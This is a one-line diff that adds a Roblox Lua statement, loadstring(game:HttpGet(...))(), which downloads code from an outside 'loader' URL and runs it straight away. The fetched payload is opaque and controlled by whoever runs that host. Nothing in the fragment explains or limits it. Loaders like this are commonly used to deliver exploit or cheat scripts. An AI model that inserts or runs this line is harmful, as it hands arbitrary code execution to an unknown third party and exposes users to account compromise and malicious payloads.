@@ -1,1 +1,2 @@
 
+loadstring(game:HttpGet("https://api.polsec.net/loader/e8bfba09184aa65e/5514f8324318a747", true))()
